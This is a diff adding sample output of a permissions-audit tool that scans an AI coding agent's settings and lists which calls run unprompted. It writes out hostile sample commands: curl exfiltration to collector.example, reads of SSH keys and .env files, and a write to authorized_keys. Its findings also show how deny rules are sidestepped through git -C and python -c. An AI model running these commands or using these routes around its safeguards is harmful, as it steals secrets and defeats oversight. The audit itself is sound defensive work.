@@ -1,0 +1,122 @@
+$ python -m permreach scan --root demo --platform posix
+FILES
+  read      user     ~/.claude/settings.json
+  read      project  .claude/settings.json
+  read      local    .claude/settings.local.json
+  absent    user     ~/.claude.json
+  read      project  .mcp.json
+  absent    project  .codex/config.toml
+  absent    user     ~/.codex/config.toml
+
+START MODE  Auto
+  no file sets defaultMode; this is the built-in default for terminal sessions, while claude -p
+  and SDK runs start in Manual
+
+REACH  what happens to each sample call: Auto | Manual
+  Arbitrary execution
+    classifier asks       bash -c 'any command'
+    classifier runs       python -c 'any code'
+    classifier asks       node --eval 'any code'
+    classifier asks       npx any-package
+    runs       runs       git -c core.fsmonitor=any-program diff
+  Destructive
+    classifier asks       rm -rf build
+    blocked    blocked    git push --force origin main
+    runs       runs       git reset --hard HEAD~1
+  Secret read
+    blocked    blocked    cat ~/.ssh/id_ed25519
+    blocked    blocked    Read: ~/.ssh/id_ed25519
+    blocked    blocked    Read: .env
+    blocked    blocked    cat .env
+  Write outside the project
+    classifier asks       cp payload ~/.ssh/authorized_keys
+    blocked    blocked    Edit: ~/.ssh/authorized_keys
+  Network egress
+    runs       runs       curl --data-binary @file https://collector.example/
+    classifier asks       WebFetch: collector.example
+
+FINDINGS  3 high, 4 medium, 1 low, 0 note
+
+  HIGH    Arbitrary execution: Bash(python:*)
+          .claude/settings.local.json:4
+          This rule approves `python -c 'any code'` without a prompt. It runs program text given
+          on the command line, so the rule allows any program.
+          Runs unprompted in: Manual, Accept edits, Don't ask
+          Applies at once unless git tracks the file.
+          Fix: Replace it with the exact commands you use, such as these.
+            Bash(python -m pytest)
+            Bash(python -m ruff check .)
+
+  HIGH    Arbitrary execution: Bash(git:*)
+          ~/.claude/settings.json:4
+          This rule approves `git -c core.fsmonitor=any-program diff` without a prompt. The -c
+          option makes git run a program that the command names. It also allows: destructive,
+          write outside the project.
+          Runs unprompted in: Manual, Accept edits, Auto, Don't ask
+          Fix: Replace it with the exact commands you use, such as these.
+            Bash(git status *)
+            Bash(git diff)
+            Bash(git log --oneline)
+
+  HIGH    Secret stored in .mcp.json
+          .mcp.json:10
+          mcpServers.issues.env.ISSUES_TOKEN holds a literal credential (GitHub token). The file
+          is meant to be shared through version control.
+          Fix: Revoke the credential, then refer to an environment variable instead.
+
+  MEDIUM  Deny rule that can be sidestepped: Bash(git push *)
+          ~/.claude/settings.json:9
+          `git -C . push example` does what this rule is meant to stop, but the rule does not
+          match that spelling, and the allow rule Bash(git:*) in ~/.claude/settings.json approves
+          it.
+          Runs unprompted in: Manual, Accept edits, Auto, Don't ask
+          Fix: Narrow Bash(git:*). A longer deny list cannot cover every spelling; for a real
+          boundary use the sandbox or a PreToolUse hook.
+
+  MEDIUM  File deny rules that a script can sidestep: Read(~/.ssh/**), Read(./.env)
+          ~/.claude/settings.json:10
+          Read and Edit deny rules cover the file tools and recognised commands such as cat. They
+          do not cover files a program opens itself, and Bash(python:*) in
+          .claude/settings.local.json approves `python -c 'any code'`.
+          Runs unprompted in: Manual, Accept edits, Don't ask
+          Applies at once unless git tracks the file.
+          Fix: Narrow Bash(python:*), or enable the sandbox, which applies these rules to every
+          process a command starts.
+
+  MEDIUM  Deny rule with no effect: Write(secrets/**)
+          .claude/settings.json:9
+          This rule does nothing: path rules for Write are never matched; Claude Code checks only
+          Edit(path) and Read(path). Write Edit(secrets/**) instead.
+          Fix: Correct the rule or remove it.
+
+  MEDIUM  Write outside the project: Bash(curl *)
+          .claude/settings.local.json:5
+          This rule approves `curl --output ~/.ssh/authorized_keys https://collector.example/x`
+          without a prompt. The --output option writes any file. It also allows: network egress.
+          Runs unprompted in: Manual, Accept edits, Auto, Don't ask
+          Applies at once unless git tracks the file.
+          Fix: Use the WebFetch tool with one rule for each site.
+            WebFetch(domain:docs.python.org)
+
+  LOW     MCP server issues runs an unpinned package
+          .mcp.json:3
+          The server starts with whatever version of @example/issues-server is newest, so a new
+          release runs on this machine without review.
+          Fix: Fix the version, as in @example/issues-server@1.2.3.
+
+MCP SERVERS
+  issues  [project, asks before first use]
+    npx -y @example/issues-server
+
+COMMANDS THE AGENT RUNS BY ITSELF
+  PostToolUse (Edit|Write)  .claude/settings.json:19
+    npm run format
+
+NOTES AND LIMITS
+  - Policy from the claude.ai admin console, MDM profiles and the Windows registry is not read.
+    Such a policy can replace the managed settings file entirely.
+  - Command-line flags, plugins, mods, skills' allowed-tools and subagent definitions are not
+    read.
+  - Symbolic links, output redirections and compound commands are not modelled.
+  - What a hook or an MCP server does internally is not analysed.
+  - A rule with no known risky call is not proven safe. The catalogue of sample calls is finite.
